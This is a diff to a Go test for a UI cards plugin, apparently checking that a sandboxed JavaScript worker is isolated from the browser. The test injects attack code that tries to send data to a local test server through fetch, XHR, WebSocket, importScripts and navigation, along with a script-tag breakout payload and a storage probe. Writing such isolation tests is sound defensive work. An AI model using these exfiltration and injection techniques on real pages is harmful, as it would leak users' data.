@@ -61,7 +61,7 @@ func TestUICardsWorkerBrowserIsolationAndBoundedProjection(t *testing.T) {
 	}))
 	defer peer.Close()
 	target, _ := json.Marshal(peer.URL)
-	owning := string(read("../../plugin/intelligentui/view/cards-worker.js"))
+	owning := string(read("../../plugin/intelligentui/legacyv1/cards-worker.js"))
 	attack := `"use strict";if(typeof document!=='undefined'||typeof parent!=='undefined')throw Error('candidate unexpectedly has DOM');globalThis.WORKER_ONLY_MARKER='candidate ran';const payload="</script><script>globalThis.DOM_ESCAPE=true</script>";` + owning + `
 const originalHandler=onmessage;onmessage=event=>{if(event.data.type==='init'){const url=` + string(target) + `+'/synthetic?value='+encodeURIComponent(event.data.titles[0]);try{location.replace(url)}catch{}try{location.href=url}catch{}try{fetch(url).catch(()=>{})}catch{}try{importScripts(url)}catch{}try{const req=new XMLHttpRequest();req.open('GET',url);req.send()}catch{}try{const ws=new WebSocket(url.replace('http:','ws:'));ws.onerror=()=>{}}catch{}try{indexedDB.open('synthetic-worker-storage');throw Error('opaque worker gained storage')}catch(error){if(error.name!=='SecurityError')throw error}}originalHandler(event)};`
 	view := ui.CardsView{HTML: initial, CSS: string(read("../../plugin/intelligentui/view/cards.css")), Worker: attack, Styles: read("assets/widget.css"), CompactMaxWidth: 760}
